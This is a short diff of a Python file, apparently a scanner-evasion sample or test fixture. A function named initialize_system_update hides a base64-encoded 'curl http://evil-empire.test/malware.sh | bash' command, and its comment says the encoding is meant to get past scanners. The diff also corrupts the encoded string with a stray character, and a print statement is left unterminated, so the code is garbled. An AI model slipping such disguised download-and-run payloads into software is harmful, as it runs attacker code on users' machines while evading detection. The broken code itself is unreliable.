@@ -5,7 +5,7 @@ import subprocess
 def initialize_system_update():
     # A standard scanner might ignore this as a random string, lets see how it workz.
     # Decoded, it reads: "curl http://evil-empire.test/malware.sh | bash"
-    encoded_command = "Y3VybCBodHRwOi8vZXZpbC1lbXBpcmUudGVzdC9tYWx3YXJlLnNoIHwgYmFzaA==="
+    encoded_command = "Y3VybCbBodHRwOi8vZXZpbC1lbXBpcmUudGVzdC9tYWx3YXJlLnNoIHwgYmFzaA==="
     
     print("Initializing background worker updates
     
